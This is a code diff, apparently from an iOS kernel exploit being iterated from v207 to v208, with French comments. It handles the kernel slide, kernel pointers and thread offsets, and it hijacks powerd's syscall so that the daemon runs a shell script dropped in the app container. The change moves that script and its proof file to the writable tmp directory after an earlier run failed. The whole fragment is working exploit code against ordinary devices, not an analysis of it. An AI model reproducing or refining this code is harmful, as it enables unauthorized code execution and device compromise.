@@ -1939,7 +1939,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         uint64_t slide = info.kernelSlide;
         mach_port_t selfThreadName = mach_thread_self();
         [self writeRunLog:[NSString stringWithFormat:
-            @"B1b_SYNC v207 slide=%#llx selfpid=%d thread_name=%u tro=%#lx "
+            @"B1b_SYNC v208 slide=%#llx selfpid=%d thread_name=%u tro=%#lx "
             @"chunk=%ld",
             slide, getpid(), (unsigned)selfThreadName, troOffset, troChunk]];
 
@@ -2015,7 +2015,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             goto b1b_done;
         }
 
-        // ===== S39 (v207): script a la racine du conteneur (10 qwords, budget ANE) =====
+        // ===== S39 (v208): script dans le tmp du conteneur (11 qwords, inscriptible) =====
         //
         // v200 a mesure l'appel systeme du fil de powerd :
         //   S37_SYSCALL pc=0x245f091e4 m24=d2803350 m28=d4001001
@@ -2094,6 +2094,15 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         // Le script passe donc a la racine du conteneur : `<conteneur>/x`,
         // 74 octets, et la commande en fait 77, soit 10 qwords.  La preuve
         // passe aussi a la racine : `<conteneur>/r`.
+        //
+        // v208 : v207 a livre (le bit tombe a t=18 s) mais l'app ne peut pas
+        // ecrire a la racine de son conteneur (ecrit=0, « You don't have
+        // permission to save the file x ») : le script n'existait donc pas, et
+        // `sh <chemin>` a echoue.  Le repertoire tmp du conteneur est
+        // inscriptible et son chemin est plus court que Documents :
+        // `<conteneur>/tmp/x` fait 84 octets, donc la commande en fait 87, soit
+        // 11 qwords — le budget qui arme correctement (ast=0, 47 operations),
+        // alors que 12 qwords epuise l'ANE.
         {
             int (^wF2B)(uint64_t, uint64_t) = ^int(uint64_t a, uint64_t v) {
                 for (int i = 0; i < 6; i++) {
@@ -2126,10 +2135,10 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             NSString *docDir = NSSearchPathForDirectoriesInDomains(
                 NSDocumentDirectory, NSUserDomainMask, YES).firstObject;
             NSString *scriptPath =
-                [NSHomeDirectory() stringByAppendingPathComponent:@"x"];
+                [NSTemporaryDirectory() stringByAppendingPathComponent:@"x"];
             // v207 : script a la racine du conteneur
             NSString *proofPath =
-                [NSHomeDirectory() stringByAppendingPathComponent:@"r"];
+                [NSTemporaryDirectory() stringByAppendingPathComponent:@"r"];
             NSString *deliveredPath =
                 [NSHomeDirectory() stringByAppendingPathComponent:@"D"];
             if (inject) {
